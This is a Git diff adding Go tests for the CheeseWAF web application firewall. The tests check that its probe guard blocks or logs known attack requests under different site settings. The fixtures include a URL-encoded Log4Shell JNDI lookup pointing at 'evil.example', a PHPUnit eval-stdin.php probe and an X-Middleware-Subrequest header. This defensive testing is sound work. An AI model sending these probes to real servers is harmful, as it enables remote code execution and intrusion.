@@ -28,6 +28,7 @@ import (
 	"github.com/LaokeQwQ/CheeseWAF/internal/config"
 	"github.com/LaokeQwQ/CheeseWAF/internal/engine"
 	"github.com/LaokeQwQ/CheeseWAF/internal/monitor"
+	"github.com/LaokeQwQ/CheeseWAF/internal/proxy"
 	"github.com/LaokeQwQ/CheeseWAF/internal/realtime"
 	"github.com/LaokeQwQ/CheeseWAF/internal/security"
 	"github.com/LaokeQwQ/CheeseWAF/internal/setup"
@@ -1178,6 +1179,135 @@ func TestBuildPipelineWiresRCEUmbrellaCategories(t *testing.T) {
 			}
 			if tc.detectorID != "" && result.DetectorID != tc.detectorID {
 				t.Fatalf("expected detector %q, got %+v", tc.detectorID, result)
+			}
+		})
+	}
+}
+
+func TestBuildPipelineBlocksHighConfidenceCVEProbeWithoutSemanticSwitch(t *testing.T) {
+	cfg := &config.Config{Sites: []config.SiteConfig{{
+		ID: "default", Enabled: true,
+		WAF: config.WAFConfig{Enabled: true, Mode: "block", ParanoiaLevel: 3},
+	}}}
+	pipeline, err := buildPipeline(cfg)
+	if err != nil {
+		t.Fatal(err)
+	}
+	request, err := http.NewRequest(http.MethodGet, "/lookup?value=%24%7Bjndi%3Aldap%3A%2F%2Fevil.example%2Fa%7D", nil)
+	if err != nil {
+		t.Fatal(err)
+	}
+	requestContext, err := engine.NewRequestContext(request, "default")
+	if err != nil {
+		t.Fatal(err)
+	}
+	result, err := pipeline.Detect(context.Background(), requestContext)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if result == nil || result.Action != engine.ActionBlock || result.DetectorID != "protection.attackguard.log4shell-jndi" {
+		t.Fatalf("CVE guard did not block the Log4Shell probe: %+v", result)
+	}
+	if !strings.Contains(result.Message, "CVE-2021-44228") {
+		t.Fatalf("CVE identifier missing from the audit reason: %+v", result)
+	}
+}
+
+func TestProbeGuardReloadAtProxyBoundary(t *testing.T) {
+	origin := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+		w.Header().Set("X-From-Origin", "yes")
+		w.WriteHeader(http.StatusNoContent)
+	}))
+	defer origin.Close()
+	cfg := config.Default()
+	cfg.Edge.Cache.Enabled = false
+	cfg.Protection.Policy.BotCC = config.ProtectionLevelOff
+	cfg.Protection.RateLimit.Enabled = false
+	cfg.Protection.IP.Whitelist = nil
+	cfg.Protection.IP.Blacklist = nil
+	cfg.Sites[0].Upstreams = []config.UpstreamConfig{{Address: origin.URL}}
+	cfg.Sites[0].WAF.Mode = "block"
+	cfg.Sites[0].WAF.ParanoiaLevel = 3
+	cfg.Sites[0].WAF.SemanticEngines = config.SemanticEngineSwitches{}
+	p, err := buildPipeline(&cfg)
+	if err != nil {
+		t.Fatal(err)
+	}
+	srv, err := proxy.NewServer(&cfg, p, discardDeliveryLogs{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer srv.Close()
+	for _, tc := range []struct {
+		guard  string
+		header bool
+		status int
+	}{
+		{"inherit", false, http.StatusNoContent},
+		{"inherit", true, http.StatusForbidden},
+		{"monitor", true, http.StatusNoContent},
+		{"off", true, http.StatusNoContent},
+		{"inherit", true, http.StatusForbidden},
+	} {
+		next := cfg
+		next.Sites = append([]config.SiteConfig(nil), cfg.Sites...)
+		next.Sites[0].WAF.AttackGuard = tc.guard
+		p, err = buildPipeline(&next)
+		if err != nil {
+			t.Fatal(err)
+		}
+		if err = srv.UpdateSitesAndPipeline(next.Sites, p); err != nil {
+			t.Fatal(err)
+		}
+		req := httptest.NewRequest(http.MethodGet, "http://localhost/index.html", nil)
+		if tc.header {
+			req.Header.Set("X-Middleware-Subrequest", "fixture")
+		}
+		rec := httptest.NewRecorder()
+		srv.Handler().ServeHTTP(rec, req)
+		if rec.Code != tc.status || (rec.Header().Get("X-From-Origin") == "yes") != (tc.status == http.StatusNoContent) {
+			t.Fatalf("mode=%q header=%t: status=%d, origin=%q, want status=%d", tc.guard, tc.header, rec.Code, rec.Header().Get("X-From-Origin"), tc.status)
+		}
+	}
+}
+
+func TestBuildPipelineScopesProbeGuardIndependently(t *testing.T) {
+	cfg := &config.Config{}
+	for _, tc := range []struct {
+		id, mode, guard string
+		level           int
+	}{
+		{"inherit", "block", "", 3}, {"explicit", "block", "inherit", 3}, {"disabled", "block", "off", 3}, {"observe", "block", "monitor", 3}, {"site-monitor", "monitor", "inherit", 3}, {"level-zero", "block", "", 0}, {"site-off", "off", "", 3},
+	} {
+		cfg.Sites = append(cfg.Sites, config.SiteConfig{ID: tc.id, Enabled: true, WAF: config.WAFConfig{
+			Enabled: true, Mode: tc.mode, AttackGuard: tc.guard, ParanoiaLevel: tc.level,
+			SemanticEngines: config.SemanticEngineSwitches{SQL: true, RCE: true, LFI: true, SSRF: true},
+		}})
+	}
+	pipe, err := buildPipeline(cfg)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for id, want := range map[string]engine.Action{
+		"inherit": engine.ActionBlock, "explicit": engine.ActionBlock, "disabled": engine.ActionPass,
+		"observe": engine.ActionLog, "site-monitor": engine.ActionLog, "level-zero": engine.ActionLog,
+		"site-off": engine.ActionPass, "unknown-site": engine.ActionPass,
+	} {
+		t.Run(id, func(t *testing.T) {
+			req, err := http.NewRequest(http.MethodGet, "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", nil)
+			if err != nil {
+				t.Fatal(err)
+			}
+			rc, err := engine.NewRequestContext(req, id)
+			if err != nil {
+				t.Fatal(err)
+			}
+			hit, err := pipe.Detect(t.Context(), rc)
+			if err != nil || hit == nil || hit.Action != want {
+				t.Fatalf("action=%v, want %v (hit=%+v, err=%v)", id, want, hit, err)
+			}
+			if want != engine.ActionPass && (hit.DetectorID != "protection.attackguard.phpunit-eval-stdin" || !strings.Contains(hit.Message, "CVE-2017-9841")) {
+				t.Fatalf("probe guard must remain active with semantic engines enabled: %+v", hit)
 			}
 		})
 	}
